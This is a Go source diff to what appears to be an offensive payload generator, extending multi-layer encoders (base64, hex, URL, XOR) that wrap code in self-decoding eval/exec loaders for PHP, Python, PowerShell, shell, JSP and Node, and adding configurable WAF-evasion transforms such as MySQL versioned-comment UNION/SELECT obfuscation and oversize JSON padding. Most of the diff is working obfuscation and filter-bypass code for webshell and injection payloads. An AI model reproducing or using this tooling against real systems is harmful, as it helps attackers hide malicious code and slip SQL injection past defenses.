@@ -15,7 +15,10 @@ import (
 	"net/url"
 	"regexp"
 	"sort"
+	"strconv"
 	"strings"
+
+	"github.com/Autumn-27/artex/config"
 )
 
 type Template struct {
@@ -104,9 +107,9 @@ func lookup(id string) (Template, bool) {
 	return Template{}, false
 }
 
-// Build renders a template, applies the encoder chain and returns a hashed,
-// self-checked payload. v1 allows exactly one encoder layer so the generated
-// decoder stays reviewable.
+// Build renders a template, applies the multi-stage encoder chain (honoring
+// config.Snapshot().Config.Payload.BypassMaxLayers when > 0) and returns a
+// hashed, self-checked payload.
 func Build(in BuildInput) (*BuildResult, error) {
 	t, ok := lookup(strings.TrimSpace(in.Template))
 	if !ok {
@@ -133,14 +136,36 @@ func Build(in BuildInput) (*BuildResult, error) {
 		Scan: scan}, nil
 }
 
+func encodeRFC3986(s string) string {
+	const hexUpper = "0123456789ABCDEF"
+	var sb strings.Builder
+	sb.Grow(len(s) * 3)
+	for i := 0; i < len(s); i++ {
+		c := s[i]
+		if (c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z') || (c >= '0' && c <= '9') || c == '-' || c == '.' || c == '_' || c == '~' {
+			sb.WriteByte(c)
+		} else {
+			sb.WriteByte('%')
+			sb.WriteByte(hexUpper[c>>4])
+			sb.WriteByte(hexUpper[c&0x0f])
+		}
+	}
+	return sb.String()
+}
+
 func encodeChain(lang, body string, chain []string) (string, []string, error) {
+	maxLayers := config.Snapshot().Config.Payload.BypassMaxLayers
 	src := body
 	applied := []string{}
 	for _, raw := range chain {
-		enc := strings.ToLower(strings.TrimSpace(raw))
-		if enc == "" {
+		spec := strings.TrimSpace(raw)
+		if spec == "" {
 			continue
 		}
+		if maxLayers > 0 && len(applied) >= maxLayers {
+			return "", nil, fmt.Errorf("编码层数超过配置上限 %d", maxLayers)
+		}
+		enc := strings.ToLower(spec)
 		var data string
 		switch {
 		case enc == "base64":
@@ -148,12 +173,13 @@ func encodeChain(lang, body string, chain []string) (string, []string, error) {
 		case enc == "hex":
 			data = hex.EncodeToString([]byte(src))
 		case enc == "url":
-			data = strings.ReplaceAll(strings.ReplaceAll(src, "%", "%25"), " ", "%20")
+			data = encodeRFC3986(src)
 		case strings.HasPrefix(enc, "xor:"):
-			key := strings.TrimPrefix(enc, "xor:")
+			key := spec[len("xor:"):]
 			if key == "" {
 				return "", nil, errors.New("xor 编码缺少 key（xor:<key>）")
 			}
+			enc = "xor:" + key
 			data = hex.EncodeToString(xorBytes([]byte(src), key))
 		default:
 			return "", nil, fmt.Errorf("未知编码 %q（支持 base64/hex/xor:<key>/url）", raw)
@@ -178,6 +204,11 @@ func xorBytes(data []byte, key string) []byte {
 }
 
 func wrapDecode(lang, enc, data string) (string, error) {
+	isXOR := len(enc) >= 4 && strings.EqualFold(enc[:4], "xor:")
+	hexKey := ""
+	if isXOR {
+		hexKey = hex.EncodeToString([]byte(enc[4:]))
+	}
 	switch strings.ToLower(lang) {
 	case "php":
 		switch {
@@ -185,9 +216,10 @@ func wrapDecode(lang, enc, data string) (string, error) {
 			return `<?php eval(base64_decode('` + data + `')); ?>`, nil
 		case enc == "hex":
 			return `<?php eval(hex2bin('` + data + `')); ?>`, nil
-		case strings.HasPrefix(enc, "xor:"):
-			key := strings.TrimPrefix(enc, "xor:")
-			return `<?php $d=hex2bin('` + data + `');$k='` + key + `';$o='';for($i=0;$i<strlen($d);$i++){$o.=$d[$i]^$k[$i%strlen($k)];}eval($o); ?>`, nil
+		case enc == "url":
+			return `<?php eval(rawurldecode('` + data + `')); ?>`, nil
+		case isXOR:
+			return `<?php $d=hex2bin('` + data + `');$k=hex2bin('` + hexKey + `');$o='';for($i=0;$i<strlen($d);$i++){$o.=$d[$i]^$k[$i%strlen($k)];}eval($o); ?>`, nil
 		}
 	case "python":
 		switch {
@@ -195,9 +227,10 @@ func wrapDecode(lang, enc, data string) (string, error) {
 			return "import base64\nexec(base64.b64decode('" + data + "').decode())\n", nil
 		case enc == "hex":
 			return "import binascii\nexec(binascii.unhexlify('" + data + "').decode())\n", nil
-		case strings.HasPrefix(enc, "xor:"):
-			key := strings.TrimPrefix(enc, "xor:")
-			return "import binascii\nd=binascii.unhexlify('" + data + "');k=b'" + key + "';exec(bytes(b^k[i%len(k)] for i,b in enumerate(d)).decode())\n", nil
+		case enc == "url":
+			return "import urllib.parse\nexec(urllib.parse.unquote('" + data + "'))\n", nil
+		case isXOR:
+			return "import binascii\nd=binascii.unhexlify('" + data + "');k=binascii.unhexlify('" + hexKey + "');exec(bytes(b^k[i%len(k)] for i,b in enumerate(d)).decode())\n", nil
 		}
 	case "powershell":
 		switch {
@@ -205,9 +238,10 @@ func wrapDecode(lang, enc, data string) (string, error) {
 			return "IEX ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('" + data + "')))\n", nil
 		case enc == "hex":
 			return "IEX ([Text.Encoding]::UTF8.GetString([byte[]](-split ('" + data + "' -replace '(..)','0x$1,') | Where-Object {$_})))\n", nil
-		case strings.HasPrefix(enc, "xor:"):
-			key := strings.TrimPrefix(enc, "xor:")
-			return "$d=[byte[]](-split ('" + data + "' -replace '(..)','0x$1,')|?{$_});$k=[Text.Encoding]::UTF8.GetBytes('" + key + "');$o=for($i=0;$i-lt$d.Length;$i++){$d[$i]-bxor$k[$i%$k.Length]};IEX ([Text.Encoding]::UTF8.GetString([byte[]]$o))\n", nil
+		case enc == "url":
+			return "IEX ([Uri]::UnescapeDataString('" + data + "'))\n", nil
+		case isXOR:
+			return "$d=[byte[]](-split ('" + data + "' -replace '(..)','0x$1,')|?{$_});$k=[byte[]](-split ('" + hexKey + "' -replace '(..)','0x$1,')|?{$_});$o=for($i=0;$i-lt$d.Length;$i++){$d[$i]-bxor$k[$i%$k.Length]};IEX ([Text.Encoding]::UTF8.GetString([byte[]]$o))\n", nil
 		}
 	case "shell":
 		switch {
@@ -215,21 +249,32 @@ func wrapDecode(lang, enc, data string) (string, error) {
 			return "#!/bin/sh\necho '" + data + "' | base64 -d | sh\n", nil
 		case enc == "hex":
 			return "#!/bin/sh\necho '" + data + "' | xxd -r -p | sh\n", nil
-		case strings.HasPrefix(enc, "xor:"):
-			key := strings.TrimPrefix(enc, "xor:")
-			return "#!/bin/sh\npython3 -c \"d=bytes.fromhex('" + data + "');k=b'" + key + "';import os;os.system(bytes(b^k[i%len(k)] for i,b in enumerate(d)).decode())\"\n", nil
+		case enc == "url":
+			return "#!/bin/sh\npython3 -c \"import urllib.parse,os;os.system(urllib.parse.unquote('" + data + "'))\"\n", nil
+		case isXOR:
+			return "#!/bin/sh\npython3 -c \"d=bytes.fromhex('" + data + "');k=bytes.fromhex('" + hexKey + "');import os;os.system(bytes(b^k[i%len(k)] for i,b in enumerate(d)).decode())\"\n", nil
 		}
 	case "jsp":
 		switch {
 		case enc == "base64":
 			return `<%@ page import="java.util.*,javax.script.*" %><% String d=new String(Base64.getDecoder().decode("` + data + `"),"UTF-8"); new ScriptEngineManager().getEngineByName("js").eval(d); %>`, nil
+		case enc == "hex":
+			return `<%@ page import="java.util.*,javax.script.*" %><% String h="` + data + `"; byte[] b=new byte[h.length()/2]; for(int i=0;i<b.length;i++){ b[i]=(byte)Integer.parseInt(h.substring(2*i,2*i+2),16); } new ScriptEngineManager().getEngineByName("js").eval(new String(b,"UTF-8")); %>`, nil
 		case enc == "url":
-			return `<% out.print("` + data + `"); %>`, nil
+			return `<%@ page import="java.net.*,java.io.*" %><% String d=URLDecoder.decode("` + data + `","UTF-8"); response.getWriter().print(URLEncoder.encode(d,"UTF-8")); %>`, nil
+		case isXOR:
+			return `<%@ page import="java.util.*,javax.script.*" %><% String h="` + data + `"; String kh="` + hexKey + `"; byte[] b=new byte[h.length()/2]; byte[] k=new byte[kh.length()/2]; for(int i=0;i<k.length;i++){ k[i]=(byte)Integer.parseInt(kh.substring(2*i,2*i+2),16); } for(int i=0;i<b.length;i++){ b[i]=(byte)(Integer.parseInt(h.substring(2*i,2*i+2),16)^k[i%k.length]); } new ScriptEngineManager().getEngineByName("js").eval(new String(b,"UTF-8")); %>`, nil
 		}
 	case "aspx":
 		switch {
 		case enc == "base64":
 			return `<%@ Page Language="C#" %><% var raw=System.Text.Encoding.UTF8.GetString(System.Convert.FromBase64String("` + data + `")); Response.Write(raw.Length); %>`, nil
+		case enc == "hex":
+			return `<%@ Page Language="C#" %><% var h="` + data + `"; var b=new byte[h.Length/2]; for(int i=0;i<b.Length;i++) b[i]=System.Convert.ToByte(h.Substring(i*2,2),16); var raw=System.Text.Encoding.UTF8.GetString(b); Response.Write(raw.Length); %>`, nil
+		case enc == "url":
+			return `<%@ Page Language="C#" %><% var raw=System.Uri.UnescapeDataString("` + data + `"); Response.Write(raw.Length); %>`, nil
+		case isXOR:
+			return `<%@ Page Language="C#" %><% var h="` + data + `"; var kh="` + hexKey + `"; var b=new byte[h.Length/2]; var k=new byte[kh.Length/2]; for(int i=0;i<k.Length;i++) k[i]=System.Convert.ToByte(kh.Substring(i*2,2),16); for(int i=0;i<b.Length;i++) b[i]=(byte)(System.Convert.ToByte(h.Substring(i*2,2),16)^k[i%k.Length]); var raw=System.Text.Encoding.UTF8.GetString(b); Response.Write(raw.Length); %>`, nil
 		}
 	case "javascript", "node":
 		switch {
@@ -237,14 +282,21 @@ func wrapDecode(lang, enc, data string) (string, error) {
 			return `eval(Buffer.from('` + data + `','base64').toString('utf8'));`, nil
 		case enc == "hex":
 			return `eval(Buffer.from('` + data + `','hex').toString('utf8'));`, nil
-		case strings.HasPrefix(enc, "xor:"):
-			key := strings.TrimPrefix(enc, "xor:")
-			return `(function(d,k){var o='';for(var i=0;i<d.length;i++)o+=String.fromCharCode(d[i]^k.charCodeAt(i%k.length));eval(o);})(Buffer.from('` + data + `','hex'),'` + key + `');`, nil
+		case enc == "url":
+			return `eval(decodeURIComponent('` + data + `'));`, nil
+		case isXOR:
+			return `(function(d,k){var o=[];for(var i=0;i<d.length;i++)o.push(d[i]^k[i%k.length]);eval(Buffer.from(o).toString('utf8'));})(Buffer.from('` + data + `','hex'),Buffer.from('` + hexKey + `','hex'));`, nil
 		}
 	case "go":
 		switch {
 		case enc == "base64":
-			return "package main\nimport (\"encoding/base64\"\n\"fmt\")\nfunc main(){ b,_:=base64.StdEncoding.DecodeString(`" + data + "`); fmt.Println(len(b)) }\n", nil
+			return fmt.Sprintf("package main\nimport (\n\t\"encoding/base64\"\n\t\"fmt\"\n)\nfunc main(){ b,_:=base64.StdEncoding.DecodeString(%q); fmt.Println(len(b)) }\n", data), nil
+		case enc == "hex":
+			return fmt.Sprintf("package main\nimport (\n\t\"encoding/hex\"\n\t\"fmt\"\n)\nfunc main(){ b,_:=hex.DecodeString(%q); fmt.Println(len(b)) }\n", data), nil
+		case enc == "url":
+			return fmt.Sprintf("package main\nimport (\n\t\"fmt\"\n\t\"net/url\"\n)\nfunc main(){ s,_:=url.PathUnescape(%q); fmt.Println(len(s)) }\n", data), nil
+		case isXOR:
+			return fmt.Sprintf("package main\nimport (\n\t\"encoding/hex\"\n\t\"fmt\"\n)\nfunc main(){ b,_:=hex.DecodeString(%q); k,_:=hex.DecodeString(%q); for i:=range b { b[i]^=k[i%%len(k)] }; fmt.Println(len(b)) }\n", data, hexKey), nil
 		}
 	}
 	return "", fmt.Errorf("语言 %s 不支持编码 %s", lang, enc)
@@ -355,6 +407,7 @@ func SupportedWebEncoders() []string {
 		"css_hex",
 		"case_alt",
 		"sql_versioned",
+		"sql_versioned:<ver>",
 		"sql_hex",
 		"sql_char",
 		"tab_split",
@@ -363,7 +416,9 @@ func SupportedWebEncoders() []string {
 		"chunked_comment",
 		"path_semicolon",
 		"multipart_safe_pad",
+		"multipart_safe_pad:<n>",
 		"oversize_json_pad",
+		"oversize_json_pad:<n>",
 		"sha256_hex",
 		"hmac_sha256:<key>",
 		"hmac_sha512:<key>",
@@ -499,16 +554,7 @@ func TransformWebPayload(raw string, chain ...string) string {
 			}
 			cur = string(b)
 		case "sql_versioned":
-			rep := strings.NewReplacer(
-				"UNION", "/*!50000UNION*/",
-				"union", "/*!50000union*/",
-				"SELECT", "/*!50000SELECT*/",
-				"select", "/*!50000select*/",
-				"AND", "/*!50000AND*/",
-				"and", "/*!50000and*/",
-				" ", "/**/",
-			)
-			cur = rep.Replace(cur)
+			cur = applySQLVersionedComment(cur, "")
 		case "tab_split":
 			cur = strings.ReplaceAll(strings.ReplaceAll(cur, " ", "\t"), "javascript:", "java\tscript:")
 		case "utf16be_bom":
@@ -576,21 +622,29 @@ func TransformWebPayload(raw string, chain ...string) string {
 			}
 			cur = sb.String()
 		case "multipart_safe_pad":
-			cur = strings.Repeat(" ", 64) + cur
+			cur = strings.Repeat(" ", resolveMultipartSafePadBytes("")) + cur
 		case "oversize_json_pad":
-			pad := strings.Repeat("a", 8200)
+			pad := strings.Repeat("a", resolveOversizeJSONPadBytes(""))
 			cur = fmt.Sprintf(`{"_pad":%q,"q":%q}`, pad, cur)
 		case "sha256_hex":
 			sum := sha256.Sum256([]byte(cur))
 			cur = hex.EncodeToString(sum[:])
 		default:
 			lowEnc := strings.ToLower(encSpec)
-			if strings.HasPrefix(lowEnc, "hmac_sha256:") {
+			switch {
+			case strings.HasPrefix(lowEnc, "sql_versioned:"):
+				cur = applySQLVersionedComment(cur, encSpec[len("sql_versioned:"):])
+			case strings.HasPrefix(lowEnc, "multipart_safe_pad:"):
+				cur = strings.Repeat(" ", resolveMultipartSafePadBytes(encSpec[len("multipart_safe_pad:"):])) + cur
+			case strings.HasPrefix(lowEnc, "oversize_json_pad:"):
+				pad := strings.Repeat("a", resolveOversizeJSONPadBytes(encSpec[len("oversize_json_pad:"):]))
+				cur = fmt.Sprintf(`{"_pad":%q,"q":%q}`, pad, cur)
+			case strings.HasPrefix(lowEnc, "hmac_sha256:"):
 				secretKey := encSpec[len("hmac_sha256:"):]
 				mac := hmac.New(sha256.New, []byte(secretKey))
 				_, _ = mac.Write([]byte(cur))
 				cur = hex.EncodeToString(mac.Sum(nil))
-			} else if strings.HasPrefix(lowEnc, "hmac_sha512:") {
+			case strings.HasPrefix(lowEnc, "hmac_sha512:"):
 				secretKey := encSpec[len("hmac_sha512:"):]
 				mac := hmac.New(sha512.New, []byte(secretKey))
 				_, _ = mac.Write([]byte(cur))
@@ -599,4 +653,73 @@ func TransformWebPayload(raw string, chain ...string) string {
 		}
 	}
 	return cur
+}
+
+func resolveOversizeJSONPadBytes(arg string) int {
+	if s := strings.TrimSpace(arg); s != "" {
+		if n, err := strconv.Atoi(s); err == nil && n > 0 {
+			if n > 16<<20 {
+				return 16 << 20
+			}
+			return n
+		}
+	}
+	if n := config.Snapshot().Config.Payload.OversizeJSONPadBytes; n > 0 {
+		if n > 16<<20 {
+			return 16 << 20
+		}
+		return n
+	}
+	return 8200
+}
+
+func resolveMultipartSafePadBytes(arg string) int {
+	if s := strings.TrimSpace(arg); s != "" {
+		if n, err := strconv.Atoi(s); err == nil && n > 0 {
+			if n > 1<<20 {
+				return 1 << 20
+			}
+			return n
+		}
+	}
+	if n := config.Snapshot().Config.Payload.MultipartSafePadBytes; n > 0 {
+		if n > 1<<20 {
+			return 1 << 20
+		}
+		return n
+	}
+	return 64
+}
+
+func resolveSQLVersionedComment(arg string) string {
+	raw := strings.TrimSpace(arg)
+	if raw == "" {
+		raw = strings.TrimSpace(config.Snapshot().Config.Payload.SQLVersionedComment)
+	}
+	raw = strings.TrimPrefix(raw, "/*!")
+	raw = strings.TrimSuffix(raw, "*/")
+	var digits strings.Builder
+	for i := 0; i < len(raw); i++ {
+		if raw[i] >= '0' && raw[i] <= '9' {
+			digits.WriteByte(raw[i])
+		}
+	}
+	if digits.Len() > 0 {
+		return digits.String()
+	}
+	return "50000"
+}
+
+func applySQLVersionedComment(cur, arg string) string {
+	ver := resolveSQLVersionedComment(arg)
+	rep := strings.NewReplacer(
+		"UNION", "/*!"+ver+"UNION*/",
+		"union", "/*!"+ver+"union*/",
+		"SELECT", "/*!"+ver+"SELECT*/",
+		"select", "/*!"+ver+"select*/",
+		"AND", "/*!"+ver+"AND*/",
+		"and", "/*!"+ver+"and*/",
+		" ", "/**/",
+	)
+	return rep.Replace(cur)
 }
